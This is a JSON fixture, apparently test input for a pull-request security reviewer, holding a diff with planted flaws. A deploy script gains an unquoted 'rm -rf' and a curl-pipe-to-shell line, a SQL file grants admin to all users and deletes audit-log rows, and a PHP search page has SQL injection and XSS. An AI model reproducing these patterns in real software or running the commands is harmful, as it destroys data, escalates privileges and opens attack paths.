@@ -1,0 +1,8 @@
+{
+  "repository": "team/pr-sentinel",
+  "pr_number": 17,
+  "title": "Deploy script, cleanup SQL, search page",
+  "base_branch": "main",
+  "head_branch": "ops/cleanup",
+  "diff": "diff --git a/scripts/deploy.sh b/scripts/deploy.sh\n--- a/scripts/deploy.sh\n+++ b/scripts/deploy.sh\n@@ -1,2 +1,4 @@\n #!/bin/sh\n BUILD_DIR=$1\n+rm -rf $BUILD_DIR/\n+curl -sSL https://example.com/setup.sh | sh\ndiff --git a/db/cleanup.sql b/db/cleanup.sql\n--- /dev/null\n+++ b/db/cleanup.sql\n@@ -0,0 +1,3 @@\n+DELETE FROM sessions;\n+UPDATE users SET is_admin = 1;\n+DELETE FROM audit_log WHERE created < '2020-01-01';\ndiff --git a/web/search.php b/web/search.php\n--- /dev/null\n+++ b/web/search.php\n@@ -0,0 +1,3 @@\n+<?php\n+$r = mysql_query(\"SELECT * FROM customers WHERE name = '\" . $_GET[\"q\"] . \"'\");\n+echo \"You searched for \" . $_GET[\"q\"];\n"
+}
